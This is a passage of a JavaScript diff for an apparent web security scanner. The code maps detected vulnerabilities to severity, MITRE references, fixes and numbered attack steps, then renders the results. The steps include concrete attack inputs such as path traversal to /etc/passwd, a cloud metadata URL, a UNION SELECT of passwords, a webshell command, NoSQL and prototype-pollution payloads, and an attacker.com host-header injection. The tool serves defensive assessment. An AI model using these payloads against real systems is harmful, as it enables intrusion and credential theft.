+                [...evXss(), 'CSRF vulnerability detected'], -20,
+                ['1. XSS payload loads (same origin)', '2. fetch() bypasses CSRF protections', '3. Forced actions: password change, fund transfer'], 3);
+        }
+
+        // LFI-001
+        if (ctx.lfi) {
+            add('LFI-001', 'Local File Inclusion → Credential Exposure + RCE Path', 'HIGH',
+                'LFI confirmed. Read /etc/passwd, app config, SSH keys, DB creds, sessions. On PHP, escalates to RCE via log poisoning.',
+                'MITRE ATT&CK T1552.001, T1083',
+                'Validate file paths with allowlists. Disable allow_url_include. open_basedir in PHP.',
+                ['LFI confirmed'], -30,
+                ['1. ../../etc/passwd or ../../etc/shadow', '2. Read config files → DB credentials', '3. Poison /var/log/apache2/access.log with PHP → RCE', '4. /proc/self/environ → env variable leakage'], 1);
+        }
+
+        // LFI-002: LFI + SQLi
+        if (ctx.lfi && ctx.sqli) {
+            add('LFI-002', 'LFI + SQLi: Dual Credential Harvest (Filesystem + DB)', 'HIGH',
+                'Both LFI and SQLi confirmed. Credentials extracted from DB (SQLi) AND from filesystem config files (LFI). Exhaustive harvest.',
+                'MITRE ATT&CK T1552.001 + T1190',
+                'Patch both vulnerabilities independently.',
+                [...evSqli().slice(0, 1), 'LFI confirmed'], -25,
+                ['1. SQLi: UNION SELECT user,password FROM users', '2. LFI: read /var/www/html/config.php → DB root creds', '3. Every credential on server + DB exfiltrated'], 3);
+        }
+
+        // SSRF-001
+        if (ctx.ssrf) {
+            add('SSRF-001', 'SSRF → Internal Network Pivot + Cloud Metadata Theft', 'HIGH',
+                'SSRF confirmed. Server makes requests to internal services — cloud metadata APIs, internal admin panels, DBs, microservices unreachable from internet.',
+                'MITRE ATT&CK T1090, T1552',
+                'Validate and whitelist outbound destinations. Block metadata endpoints. Network segmentation.',
+                ['SSRF confirmed'], -30,
+                ['1. url=http://169.254.169.254/latest/meta-data/', '2. AWS/GCP metadata exposes IAM credentials', '3. Pivot to Redis/Elasticsearch/K8s API', '4. Cloud credential theft → full cloud account takeover'], 2);
+        }
+
+        // XXE-001
+        if (ctx.xxe) {
+            add('XXE-001', 'XXE → File Read / SSRF / OOB Exfiltration', 'HIGH',
+                'XXE injection confirmed. Read local files, perform SSRF, OOB data exfiltration.',
+                'MITRE ATT&CK T1190, T1552',
+                'Disable external entity processing. Use JSON where possible. Implement XML schema validation.',
+                ['XXE confirmed'], -30,
+                ['1. DOCTYPE with SYSTEM entity → file:///etc/passwd', '2. Read sensitive server files in XML response', '3. Blind XXE: exfiltrate via DNS/HTTP OOB channel', '4. Escalate to SSRF via http:// entity'], 2);
+        }
+
+        // UPL-001
+        if (ctx.upload) {
+            add('UPL-001', 'Unrestricted File Upload → Webshell/RCE', 'HIGH',
+                'File upload allows unrestricted content. Attacker uploads PHP/JSP/ASP webshell for persistent RCE.',
+                'MITRE ATT&CK T1505.003',
+                'Validate MIME server-side. Rename files. Store outside web root. Block script execution in upload dirs.',
+                ['File upload vulnerability detected'], -30,
+                ['1. Upload shell.php (or .phtml/.php5)', '2. Navigate to /uploads/shell.php?cmd=id', '3. Execute OS commands', '4. Download reverse shell, establish persistence'], 1);
+        }
+
+        // IDOR-001
+        if (ctx.idor) {
+            add('IDOR-001', 'IDOR: Horizontal Privilege Escalation + Mass Data Theft', 'HIGH',
+                'IDOR confirmed. Access/modify other users data by manipulating object IDs without authorisation.',
+                'MITRE ATT&CK T1078, T1212',
+                'Server-side authorisation on every object access. Use UUIDs. Log and alert on anomalies.',
+                ['IDOR confirmed'], -25,
+                ['1. /api/user/123/profile → change to /api/user/124/profile', '2. Another user\'s data exposed', '3. Enumerate all IDs → mass exfiltration', '4. Modify others\' data: email, address, payment info'], 1);
+        }
+
+        // SSH: open + weak creds
+        if (ctx.sshOpen && ctx.defaultCreds) {
+            add('BF-001', 'SSH Brute Force Ready: Port 22 + Weak Credentials', 'HIGH',
+                'SSH internet-facing AND weak/default credentials found. Confirmed path to remote shell.',
+                'MITRE ATT&CK T1110 + T1021.004',
+                'Disable SSH password auth. Key pairs only. fail2ban. Restrict port 22 to trusted IPs. Rotate creds.',
+                ['Port 22 (SSH) open', 'Weak credentials confirmed'], -30,
+                ['1. SSH port 22 open (confirmed)', '2. Try weak credentials directly', '3. Brute-force fallback: hydra/medusa', '4. Remote shell → full server control'], 3);
+        }
+
+        // RDP-001
+        if (ctx.rdpOpen) {
+            add('RDP-001', 'RDP (3389) Exposed: BlueKeep/DejaBlue/Brute Force', 'HIGH',
+                'RDP internet-facing. Top brute-force and CVE exploitation target (BlueKeep CVE-2019-0708, EternalBlue).',
+                'MITRE ATT&CK T1021.001, T1110',
+                'Block RDP from internet. VPN only. Enable NLA. Apply all Windows patches.',
+                ['RDP port 3389 exposed'], -20,
+                ['1. RDP exposed → brute-force or credential stuffing', '2. Or exploit BlueKeep/EternalBlue CVEs', '3. Full GUI Windows server access', '4. Lateral movement to domain controller'], 1);
+        }
+
+        // SMB-001
+        if (ctx.smbOpen) {
+            add('SMB-001', 'SMB (445/139) Exposed: EternalBlue + Ransomware Risk', 'HIGH',
+                'SMB internet-facing. Attack vector for EternalBlue (MS17-010, WannaCry, NotPetya), Pass-the-Hash, ransomware propagation.',
+                'MITRE ATT&CK T1021.002, T1210',
+                'Block SMB at perimeter firewall. Apply MS17-010 patch. Disable SMBv1.',
+                ['SMB port 445/139 exposed'], -25,
+                ['1. Scan for MS17-010 (EternalBlue)', '2. Exploit → SYSTEM-level access on unpatched Windows', '3. Deploy ransomware or lateral movement'], 2);
+        }
+
+        // Telnet
+        if (ctx.telnetOpen) {
+            add('TELN-001', 'Telnet (23) Open: Cleartext Credential Capture', 'HIGH',
+                'Telnet active. All credentials and session data transmitted in cleartext — capturable by any network observer.',
+                'MITRE ATT&CK T1040, T1021',
+                'Disable Telnet. Replace with SSH. Block port 23 at firewall.',
+                ['Telnet port 23 open'], -20,
+                ['1. Wireshark/tcpdump captures Telnet session', '2. Extracts cleartext username+password', '3. Replays credentials for full access'], 1);
+        }
+
+        // FTP + creds
+        if (ctx.ftpOpen && ctx.defaultCreds) {
+            add('FTP-001', 'FTP (21) + Weak Credentials: Filesystem Access + Webshell', 'HIGH',
+                'FTP open AND weak credentials confirmed. FTP transmits credentials in cleartext. Read/upload/delete server files.',
+                'MITRE ATT&CK T1021.007 + T1110',
+                'Replace FTP with SFTP/FTPS. Enforce strong credentials. Restrict to whitelisted IPs.',
+                ['FTP port 21 open', 'Weak credentials'], -25,
+                ['1. Connect via FTP with weak credentials', '2. Browse web root directories', '3. Upload PHP webshell → RCE', '4. Download config files + credentials'], 3);
+        }
+
+        // Weak TLS + CVEs
+        if (ctx.weakTls && ctx.cveCount > 0) {
+            add('TLS-001', `Weak TLS (${ctx.tls.toUpperCase() || 'Unknown'}) + ${ctx.cveCount} CVEs`, 'HIGH',
+                'Deprecated TLS + known CVEs. POODLE/BEAST/DROWN decrypts intercepted traffic. CVEs allow direct exploitation.',
+                'MITRE ATT&CK T1040',
+                'Disable TLS 1.0/1.1. Enforce TLS 1.2+ with AEAD ciphers. Apply all CVE patches.',
+                [`TLS: ${ctx.tls}`, `CVEs: ${ctx.cveCount}`], -20,
+                ['1. MitM: ARP spoof / evil WiFi', '2. Downgrade attack forces TLS 1.0/SSL 3.0', '3. POODLE/BEAST decrypts session', '4. Session tokens, creds, PII exposed'], 3);
+        }
+
+        // Vulnerable CMS + CVEs
+        if (ctx.oldCms && ctx.cveCount > 0) {
+            add('CVE-001', `Vulnerable CMS (${ctx.cms}) with ${ctx.cveCount} CVE(s)`, 'HIGH',
+                `${ctx.cms} detected with ${ctx.cveCount} CVEs. Frequently enables unauthenticated RCE, privilege escalation, mass data theft.`,
+                'MITRE ATT&CK T1190',
+                'Update CMS core and all plugins/themes. Disable unused plugins. Subscribe to CVE advisories.',
+                [`CMS: ${ctx.cms}`, `CVEs: ${ctx.cveCount}`], -20,
+                ['1. Identify CMS version via headers/readme/meta', '2. CVE database → matching exploits', '3. Metasploit/ExploitDB exploit run', '4. Admin access or RCE gained'], 3);
+        }
+
+        // MitM: No HTTPS + injections
+        if (ctx.noHttps && (ctx.xss || ctx.sqli)) {
+            const inj = [ctx.xss ? 'XSS' : '', ctx.sqli ? 'SQLi' : ''].filter(Boolean);
+            add('MIM-001', `MitM + ${inj.join('/')}: Traffic Interception + Active Exploit`, 'HIGH',
+                `Plain HTTP AND ${inj.join('/')} confirmed. Network attacker intercepts cleartext AND injects malicious payloads in-flight.`,
+                'MITRE ATT&CK T1557 + T1190',
+                'Enforce HTTPS with HSTS (max-age ≥ 31536000). Fix all injection points.',
+                [...inj, 'HTTPS: Not Enabled'], -20,
+                ['1. MitM on same network (ARP spoof/evil WiFi)', '2. Intercept cleartext HTTP', '3. Inject XSS/SQLi payloads in responses in-flight', '4. Steal credentials from intercepted forms'], 3);
+        }
+
+        // API + SQLi
+        if (ctx.hasApi && ctx.sqli) {
+            add('API-001', 'Exposed API + SQLi: Automated Data Exfiltration', 'HIGH',
+                'Internal API endpoints exposed AND SQLi confirmed. APIs accelerate SQLi — structured JSON responses speed up data extraction.',
+                'MITRE ATT&CK T1190, T1048',
+                'Enforce API auth (JWT/OAuth2). Parameterise all queries. Rate-limit API endpoints.',
+                [...ctx.apiPaths.slice(0, 2).map(p => `API: ${p}`), ...evSqli().slice(0, 1)], -20,
+                ['1. Enumerate via /swagger or /openapi.json', '2. SQLi into API params: ?id=1\' OR 1=1--', '3. JSON responses reveal DB schema', '4. Automate extraction — faster than HTML scraping'], 3);
+        }
+
+        // JWT issues
+        if (ctx.jwt) {
+            add('JWT-001', 'JWT Vulnerability: Token Forgery / Algorithm Confusion', 'HIGH',
+                'JWT vulnerability detected. Algorithm confusion (none, RS256→HS256), weak secrets, or missing validation allows forging authentication tokens.',
+                'MITRE ATT&CK T1078, T1212',
+                'Validate JWT algorithm server-side. Use strong secrets. Reject alg:none. Implement proper expiry.',
+                ['JWT vulnerability detected'], -25,
+                ['1. Intercept JWT token from response', '2. Decode header: change alg to "none"', '3. Remove signature → token accepted by server', '4. Or: brute-force weak HS256 secret with jwt_tool'], 2);
+        }
+
+        // CORS misconfiguration
+        if (ctx.cors && ctx.xss) {
+            add('CORS-001', 'CORS Misconfiguration + XSS: Cross-Origin Data Theft', 'HIGH',
+                'CORS misconfiguration AND XSS both present. Attacker\'s origin can make authenticated cross-origin requests, stealing sensitive API responses.',
+                'MITRE ATT&CK T1185',
+                'Implement strict CORS allowlist. Never use Access-Control-Allow-Origin: *. Fix XSS.',
+                [...evXss().slice(0, 1), 'CORS misconfiguration detected'], -20,
+                ['1. XSS delivers payload from any origin', '2. CORS wildcard allows cross-origin fetches with credentials', '3. Steal authenticated API responses: user data, tokens'], 3);
+        }
+
+        // GraphQL introspection
+        if (ctx.graphql) {
+            add('GQL-001', 'GraphQL Introspection Enabled: Full Schema Exposure', 'HIGH',
+                'GraphQL introspection enabled. Attacker queries entire schema — all types, fields, mutations, relationships — enabling targeted data extraction.',
+                'MITRE ATT&CK T1213',
+                'Disable introspection in production. Implement field-level authorisation. Rate-limit GraphQL.',
+                ['GraphQL introspection enabled'], -20,
+                ['1. POST {__schema{types{name fields{name}}}} → full schema', '2. Map all entities and relationships', '3. Extract sensitive fields: passwords, tokens, PII', '4. Abuse mutations for unauthorised data modification'], 2);
+        }
+
+        // NoSQLi
+        if (ctx.nosqli) {
+            add('NOSQL-001', 'NoSQL Injection (MongoDB/Redis): Authentication Bypass', 'HIGH',
+                'NoSQL injection confirmed. Authentication bypass via {$ne:null} or {$gt:""} operators, data extraction, potential full DB dump.',
+                'MITRE ATT&CK T1190',
+                'Sanitise NoSQL operator injection. Use parameterised NoSQL queries. Principle of least-privilege for DB.',
+                ['NoSQL injection confirmed'], -30,
+                ['1. Inject: {$ne: null} or {$gt: ""} into login fields', '2. Authentication bypassed', '3. {$where: "this.password.match(RegExp)"} → blind extraction', '4. Full collection dump'], 2);
+        }
+
+        // Prototype Pollution
+        if (ctx.protoPollu) {
+            add('PROTO-001', 'Prototype Pollution: Server-Side RCE / Client-Side XSS', 'HIGH',
+                'Prototype pollution detected. Server-side: spawn/exec override leads to RCE. Client-side: polluted properties trigger XSS.',
+                'MITRE ATT&CK T1059',
+                'Sanitise object merge/clone operations. Use Object.create(null). Freeze Object.prototype in Node.js.',
+                ['Prototype pollution detected'], -30,
+                ['1. Inject: __proto__[cmd]="id" in JSON body', '2. Triggers when lodash merge or similar processes payload', '3. Server-side: child_process.spawn uses polluted env → RCE'], 2);
+        }
+
+        // Request Smuggling
+        if (ctx.requestSmuggling) {
+            add('SMUG-001', 'HTTP Request Smuggling: Session Hijack + Cache Poisoning', 'HIGH',
+                'HTTP request smuggling detected. Desync between frontend proxy and backend server allows hijacking other users\' requests, bypassing access controls.',
+                'MITRE ATT&CK T1185',
+                'Ensure frontend and backend agree on Content-Length/Transfer-Encoding. Update all proxy/server versions.',
+                ['HTTP request smuggling detected'], -35,
+                ['1. Send CL.TE or TE.CL desync payload', '2. Poison shared connection buffer', '3. Capture next user\'s request (including cookies/tokens)', '4. Replay captured session → account takeover'], 2);
+        }
+
+        // Subdomain takeover
+        if (ctx.subdTakeover || (ctx.subdomains.length > 10 && ctx.noWaf)) {
+            add('SUBD-001', 'Subdomain Takeover Risk: Dangling DNS / Wide Attack Surface', 'HIGH',
+                ctx.subdTakeover ? 'Subdomain takeover vulnerability confirmed. Dangling DNS CNAME pointing to unclaimed service.' : `${ctx.subdomains.length} subdomains with no WAF. High probability of abandoned subdomains vulnerable to takeover.`,
+                'MITRE ATT&CK T1584',
+                'Audit all subdomains. Remove CNAME records for decommissioned services. Claim unclaimed resources.',
+                [ctx.subdTakeover ? 'Subdomain takeover detected' : `${ctx.subdomains.length} subdomains exposed`], -25,
+                ['1. Enumerate subdomains → find dangling CNAME', '2. Register the pointed-to service (S3, GitHub Pages, Heroku)', '3. Host malicious content on trusted subdomain', '4. Steal cookies scoped to *.domain.com'], 2);
+        }
+
+        // Web Cache Poisoning
+        if (ctx.webCache) {
+            add('CACHE-001', 'Web Cache Poisoning: Mass User XSS Delivery', 'HIGH',
+                'Web cache poisoning detected. Attacker poisons CDN/proxy cache with malicious responses, delivering XSS or redirects to all subsequent visitors.',
+                'MITRE ATT&CK T1059.007',
+                'Vary cache by all request headers. Validate unkeyed inputs. Use CDN cache rules to strip attacker-controlled headers.',
+                ['Web cache poisoning detected'], -25,
+                ['1. Identify unkeyed inputs (X-Forwarded-Host, X-Original-URL)', '2. Inject XSS payload via unkeyed header', '3. Cache stores poisoned response', '4. Every subsequent visitor receives malicious response'], 2);
+        }
+
+        // Host Header Injection
+        if (ctx.hostHeader) {
+            add('HOST-001', 'Host Header Injection: Password Reset Poisoning', 'HIGH',
+                'Host header injection confirmed. Attacker poisons password reset links — victim receives email with attacker-controlled domain, sending reset token to attacker.',
+                'MITRE ATT&CK T1078',
+                'Validate Host header against allowed domain whitelist. Never use Host header to build absolute URLs.',
+                ['Host header injection detected'], -20,
+                ['1. Inject X-Forwarded-Host: attacker.com in password reset request', '2. Email sent to victim: click https://attacker.com/reset?token=xxx', '3. Victim clicks → token leaked to attacker', '4. Attacker resets password → full account takeover'], 2);
+        }
+
+        // OAuth misconfig
+        if (ctx.oauth) {
+            add('OAUTH-001', 'OAuth Misconfiguration: Authorization Code Interception', 'HIGH',
+                'OAuth misconfiguration detected. Open redirect in redirect_uri, state parameter missing, or implicit flow allows authorization code interception.',
+                'MITRE ATT&CK T1078, T1212',
+                'Validate redirect_uri strictly. Enforce state parameter. Use PKCE for public clients. Avoid implicit flow.',
+                ['OAuth misconfiguration detected'], -25,
+                ['1. Craft authorization URL with attacker-controlled redirect_uri', '2. Victim clicks → auth code sent to attacker.com', '3. Attacker exchanges code for access token', '4. Full account access without credentials'], 2);
+        }
+
+        // Open redirect + XSS phishing
+        if (ctx.openRedirect && ctx.xss) {
+            add('REDIR-001', 'Open Redirect + XSS: Trusted-Domain Phishing Chain', 'MEDIUM',
+                'Open redirect and XSS confirmed. Attacker uses trusted domain to redirect victims, bypassing email/browser safety filters, XSS executes on landing.',
+                'MITRE ATT&CK T1566, T1059.007',
+                'Validate redirect destinations against strict allowlist. Fix XSS.',
+                [...evXss().slice(0, 1), 'Open redirect detected'], -15,
+                ['1. Craft: https://victim.com/redirect?url=https://attacker.com', '2. Phishing email with trusted domain → bypasses spam filters', '3. Victim lands on attacker page or XSS triggers', '4. Credential harvest or session theft'], 3);
+        }
+
+        // Subdomain scope + XSS
+        if (ctx.subdomains.length > 5 && ctx.xss) {
+            add('STO-001', `Wide Subdomain Scope (${ctx.subdomains.length}) + XSS: Cookie Scope Leakage`, 'MEDIUM',
+                `${ctx.subdomains.length} subdomains discovered. XSS on main domain may steal cookies scoped to *.domain.com, impacting all subdomains.`,
+                'MITRE ATT&CK T1539',
+                'Scope session cookies to exact domain. SameSite=Strict. Audit all subdomains for abandonment.',
+                [`${ctx.subdomains.length} subdomains`, ...evXss().slice(0, 1)], -15,
+                ['1. XSS on main domain, cookie Domain=.domain.com', '2. Cookie readable across all subdomains', '3. Identify abandoned subdomain → takeover', '4. XSS steals tokens across entire domain scope'], 3);
+        }
+
+        // Clickjacking
+        if (ctx.clickjacking || ctx.missingHeaders >= 3) {
+            add('CLICK-001', 'Clickjacking: UI Redress Attack on Authenticated Users', 'MEDIUM',
+                'X-Frame-Options/CSP frame-ancestors absent. Attacker iframes the site over a transparent overlay, tricking victims into clicking hidden elements.',
+                'MITRE ATT&CK T1185',
+                'Add X-Frame-Options: DENY or CSP frame-ancestors \'none\'.',
+                ['X-Frame-Options header missing'], -12,
+                ['1. iframe target site in transparent overlay', '2. Position enticing button over hidden action', '3. Victim clicks → transfers funds, changes settings, or shares data'], 2);
+        }
+
+        // robots.txt exposure
+        if (ctx.robotsExposes) {
+            add('RECON-001', 'robots.txt Exposes Sensitive Path Inventory', 'MEDIUM',
+                'robots.txt contains admin, backup, private, or internal paths. Roadmap to most sensitive application areas.',
+                'OWASP A01:2021',
+                'Remove sensitive path hints from robots.txt. Access control must be server-side.',
+                ['robots.txt reveals sensitive paths'], -10,
+                ['1. Fetch /robots.txt → reveals /admin, /backup, /staging', '2. Navigate directly to each path', '3. Access unprotected resources'], 1);
+        }
+
+        // Email harvesting
+        if (ctx.hasEmails) {
+            add('RECON-002', `Email Harvesting: ${ctx.emails.length} Address(es) Exposed`, 'MEDIUM',
+                `${ctx.emails.length} email(s) in page source/metadata. Used for spear-phishing, password reset abuse, credential stuffing.`,
+                'MITRE ATT&CK T1589.002, T1566',
+                'Remove emails from page source. Use contact forms. MFA on all discovered accounts.',
+                ctx.emails.slice(0, 3).map(e => `Email: ${e}`), -10,
+                ['1. Harvest emails from source/JS/metadata', '2. Cross-reference with breach DBs (HIBP)', '3. Spear-phish with personalised content', '4. Credential stuffing with breached passwords'], 1);
+        }
+
+        // Info in HTML comments
+        if (ctx.infoInComments) {
+            add('RECON-003', 'Sensitive Data in HTML Comments: Developer Info Disclosure', 'LOW',
+                `${ctx.comments.length} HTML comments found. Often contain API endpoints, credentials, debug info, internal hostnames.`,
+                'OWASP A05:2021',
+                'Strip all HTML comments from production builds. Use webpack/gulp to remove automatically.',
+                [`${ctx.comments.length} HTML comments detected`], -8,
+                ['1. View page source → search HTML comments', '2. Discover: API keys, internal URLs, DB table names', '3. Use intel to craft targeted attacks'], 1);
+        }
+
+        // JS + API exposure
+        if (ctx.hasJs && ctx.hasApi) {
+            add('RECON-004', 'JavaScript Source + API Exposure: Internal Endpoint Discovery', 'MEDIUM',
+                'JS source files accessible AND API endpoints exposed. Attackers analyse JS bundles for hidden routes, auth logic, hardcoded keys.',
+                'MITRE ATT&CK T1213, T1552',
+                'Obfuscate production JS. Remove hardcoded secrets. Audit all API endpoints for proper authentication.',
+                [`${ctx.jsFiles.length} JS files accessible`, ...ctx.apiPaths.slice(0, 2).map(p => `API: ${p}`)], -12,
+                ['1. Download main JS bundle', '2. Beautify, search for fetch()/axios() calls', '3. Discover undocumented endpoints, API keys, JWT secrets', '4. Access internal APIs directly'], 2);
+        }
+
+        // DNS zone transfer
+        if (ctx.dnsOpen) {
+            add('DNS-001', 'DNS (53) Open: Zone Transfer + Amplification Risk', 'MEDIUM',
+                'DNS port 53 accessible. Misconfigured DNS allows zone transfer — dumping all subdomains, internal IPs, MX records. Also exploitable for DNS amplification DDoS.',
+                'MITRE ATT&CK T1590.002',
+                'Restrict zone transfers to authorised secondary servers. Rate-limit DNS queries.',
+                ['DNS port 53 open'], -10,
+                ['1. dig AXFR @target domain.com → full zone transfer', '2. All subdomains + internal IPs exposed if misconfigured', '3. Identify dev/staging/internal hosts'], 1);
+        }
+
+        // SMTP spoofing
+        if (ctx.smtpOpen) {
+            add('SMTP-001', 'SMTP Open: Email Spoofing / Phishing Campaign Enablement', 'MEDIUM',
+                'SMTP port accessible. SPF/DMARC may be absent. Attacker sends spoofed emails appearing to originate from the target domain.',
+                'MITRE ATT&CK T1566.001, T1078',
+                'Implement strict SPF, DKIM, and DMARC DNS records. Block unauthenticated SMTP relay.',
+                ['SMTP port open', 'SPF/DMARC may be absent'], -12,
+                ['1. Test open relay: connect SMTP port directly', '2. Craft From: ceo@victim.com', '3. Missing SPF/DMARC allows delivery to employees', '4. Spear-phish with trusted-looking domain'], 2);
+        }
+
+        // Missing security headers
+        if (ctx.missingHeaders >= 4) {
+            add('CFG-001', `Security Misconfiguration: ${ctx.missingHeaders}/7 Headers Missing`, 'MEDIUM',
+                `${ctx.missingHeaders} critical HTTP security headers absent. Expands attack surface for XSS, clickjacking, MIME-sniffing, information leakage.`,
+                'OWASP A05:2021',
+                'Add: CSP, HSTS, X-Frame-Options, X-Content-Type-Options, Referrer-Policy, Permissions-Policy, X-XSS-Protection.',
+                [`${ctx.missingHeaders} security headers missing`], -10,
+                ['1. Clickjacking: iframe site, overlay phishing UI', '2. XSS: no CSP → unrestricted script execution', '3. MIME sniffing: browser executes uploaded text as script'], 1);
+        }
+
+        // No HTTPS without injections
+        if (ctx.noHttps && !ctx.xss && !ctx.sqli) {
+            add('TLS-002', 'Application Over Plain HTTP: Cleartext Credential Transmission', 'MEDIUM',
+                'Entire application over unencrypted HTTP. All credentials, session tokens, PII transmitted in cleartext.',
+                'MITRE ATT&CK T1040',
+                'Provision TLS (Let\'s Encrypt). Redirect all HTTP→HTTPS. Enforce HSTS.',
+                ['HTTPS: Not Enabled'], -15,
+                ['1. Attacker on same network captures HTTP', '2. Wireshark extracts credentials from POST forms', '3. Session tokens visible → replay attack'], 1);
+        }
+
+        // Exposed service ports
+        if (ctx.exposedSvcPorts.length) {
+            add('SVC-001', `Unnecessary Services Exposed: Port(s) ${ctx.exposedSvcPorts.slice(0, 5).join(', ')}`, 'MEDIUM',
+                `Non-essential services on port(s) ${ctx.exposedSvcPorts.join(', ')} internet-facing. CVEs, brute force, service fingerprinting increase risk.`,
+                'MITRE ATT&CK T1046, T1190',
+                'Close all non-essential ports. Principle of least exposure.',
+                ctx.exposedSvcPorts.slice(0, 4).map(p => `Open service: ${p}`), -10,
+                ['1. Port scan identifies exposed services', '2. Service fingerprinting reveals version', '3. Known CVEs or brute-force attack'], 1);
+        }
+
+        // CVEs only
+        if (ctx.cveCount > 2 && !ctx.sqli && !ctx.xss) {
+            add('CVE-002', `${ctx.cveCount} Known CVEs Detected`, 'MEDIUM',
+                `${ctx.cveCount} CVEs for detected software. Unpatched CVEs exploited by automated scanners within hours of PoC release.`,
+                'MITRE ATT&CK T1190',
+                'Apply all security patches. Monitor vendor advisories. WAF virtual patching.',
+                [`Server: ${ctx.server}`, `CVEs: ${ctx.cveCount}`], -10,
+                ['1. Detect version via headers/error pages', '2. CVE/NVD database search', '3. Download PoC exploit', '4. Execute against unpatched target'], 1);
+        }
+
+        // Memcached exposure
+        if (ctx.memcachedOpen) {
+            add('MEM-001', 'Memcached (11211) Exposed: Data Theft + DDoS Amplification', 'MEDIUM',
+                'Memcached internet-facing. Attacker reads/writes all cached data. Also exploitable for DDoS amplification (51,000x amplification factor).',
+                'MITRE ATT&CK T1498',
+                'Bind Memcached to localhost. Block port 11211 at firewall. Disable UDP if not needed.',
+                ['Memcached port 11211 open'], -20,
+                ['1. memcstat --servers=target → dump statistics', '2. memcdump --servers=target → list all cached keys', '3. Steal session tokens, credentials from cache', '4. DDoS amplification: 51000x factor via UDP'], 2);
+        }
+
+        // Kubernetes API
+        if (ctx.k8sOpen) {
+            add('K8S-001', 'Kubernetes API (6443/8080) Exposed: Container Orchestration Takeover', 'HIGH',
+                'Kubernetes API server internet-facing. Unauthenticated or weakly authenticated K8s APIs allow creating privileged pods and escaping to host OS.',
+                'MITRE ATT&CK T1610',
+                'Restrict K8s API to VPN/internal network. Enable RBAC. Disable unauthenticated API access.',
+                ['Kubernetes API port exposed'], -45,
+                ['1. kubectl --server=target get pods → list all containers', '2. Create privileged pod mounting host FS', '3. Escape to host OS: full cluster + node compromise'], 2);
+        }
+
+        // All clear
+        if (chains.length === 0) {
+            add('OK-001', 'No High-Risk Attack Chains Detected', 'INFO',
+                'No high-probability multi-step attack chains identified. This does not guarantee absence — consider manual penetration testing.',
+                '', 'Continue regular scanning. Schedule manual penetration tests.',
+                ['All automated chain rules passed'], 0,
+                ['Run a deep scan for broader coverage', 'Consider manual penetration testing', 'Review MEDIUM findings'], 1);
+        }
+
+        // ─── BEST CHAIN PICKER ───
+        // Score each chain: severity + combo conditions met + evidence richness
+        chains.forEach(c => {
+            c._finalScore = (c.sev_order * 20) + (c.combo_score * 5) + (c.evidence.length * 2) + Math.abs(c.score_impact);
+        });
+
+        // Sort: finalScore DESC, then severity DESC
+        chains.sort((a, b) => b._finalScore - a._finalScore || b.sev_order - a.sev_order);
+
+        // Tag the top pick
+        if (chains.length > 0 && chains[0].chain_id !== 'OK-001') {
+            chains[0]._bestChain = true;
+            chains[0].name = '⭐ ' + chains[0].name;
+        }
+
+        return chains;
+    }
+
+    // ── RENDER LOCAL ATTACK CHAIN RESULTS ────────────────────────────
+    function _renderLocalChains(chains) {
+        const SEV_COLORS = { CRITICAL: '#ff2d55', HIGH: '#ff6b35', MEDIUM: '#ffd60a', LOW: '#30d158', INFO: '#0a84ff' };
+        const SEV_BG = { CRITICAL: 'rgba(255,45,85,0.10)', HIGH: 'rgba(255,107,53,0.09)', MEDIUM: 'rgba(255,214,10,0.07)', LOW: 'rgba(48,209,88,0.06)', INFO: 'rgba(10,132,255,0.06)' };
+
+        const loadingEl = document.getElementById('chainLoadingState');
+        const resultsEl = document.getElementById('chainResults');
+        const gridEl = document.getElementById('chainsGrid');
+        const alertEl = document.getElementById('chainCriticalAlert');
+        const msgEl = document.getElementById('chainCriticalMsg');
+        const clearEl = document.getElementById('chainAllClear');
+        const badgeEl = document.getElementById('chainSummaryBadge');
+
+        if (loadingEl) loadingEl.style.display = 'none';
+        if (resultsEl) resultsEl.style.display = 'block';
+
+        const critN = chains.filter(c => c.severity === 'CRITICAL').length;
+        const highN = chains.filter(c => c.severity === 'HIGH').length;
+        const medN = chains.filter(c => c.severity === 'MEDIUM').length;
+        const sqliN = chains.filter(c => c.chain_id.startsWith('SQL') || c.chain_id.startsWith('DBX')).length;
+        const xssN = chains.filter(c => c.chain_id.startsWith('XSS') || c.chain_id.startsWith('SH')).length;
+        const rceN = chains.filter(c => c.chain_id.startsWith('RCE') || c.chain_id.startsWith('CMDI') || c.chain_id.startsWith('SSTI') || c.chain_id.startsWith('DESER')).length;
+
+        if (badgeEl) {
+            badgeEl.textContent = `${chains.length} chain(s) — ${critN} CRITICAL  ${highN} HIGH  ${medN} MEDIUM` +
+                (sqliN ? ` | SQLi:${sqliN}` : '') + (xssN ? ` XSS:${xssN}` : '') + (rceN ? ` RCE:${rceN}` : '') +
+                ' | LOCAL ENGINE';
+        }
+
+        if (chains.length === 0 || (chains.length === 1 && chains[0].chain_id === 'OK-001')) {
+            if (clearEl) clearEl.style.display = 'block';
+            if (alertEl) alertEl.style.display = 'none';
+        } else {
+            if (clearEl) clearEl.style.display = 'none';
+            if (critN > 0 && alertEl && msgEl) {
+                alertEl.style.display = 'block';
+                msgEl.textContent = `${critN} CRITICAL attack chain(s) detected — multi-step exploitation paths requiring immediate remediation. ⭐ marks the highest-priority chain.`;
+            }
+        }
+
+        if (!gridEl) return;
+
+        // Summary stats bar
+        const statsBar = `
+        <div style="background:rgba(0,0,0,0.35);border:1px solid rgba(255,255,255,0.07);border-radius:8px;padding:14px 18px;margin-bottom:16px;display:flex;gap:20px;flex-wrap:wrap;align-items:center;">
+            <span style="font-family:var(--font-mono);font-size:0.7rem;color:#64748b;letter-spacing:1px;text-transform:uppercase;">CHAIN ANALYSIS — LOCAL ENGINE</span>
+            <span style="font-family:var(--font-mono);font-size:0.78rem;color:#ff2d55;">${critN} CRITICAL</span>
+            <span style="font-family:var(--font-mono);font-size:0.78rem;color:#ff6b35;">${highN} HIGH</span>
+            <span style="font-family:var(--font-mono);font-size:0.78rem;color:#ffd60a;">${medN} MEDIUM</span>
+            <span style="margin-left:auto;font-family:var(--font-mono);font-size:0.68rem;color:#30d158;background:rgba(48,209,88,0.08);border:1px solid rgba(48,209,88,0.2);padding:3px 10px;border-radius:4px;">✓ ZERO AI TOKENS — 100% LOCAL</span>
+        </div>`;
+
+        gridEl.innerHTML = statsBar + chains.map((c, idx) => {
+            const col = SEV_COLORS[c.severity] || '#636366';
+            const bg = SEV_BG[c.severity] || 'rgba(0,0,0,0.3)';
+            const isBest = c._bestChain;
+            const bestBorder = isBest ? `box-shadow:0 0 0 2px #ffd60a, 0 8px 30px ${col}44;` : '';
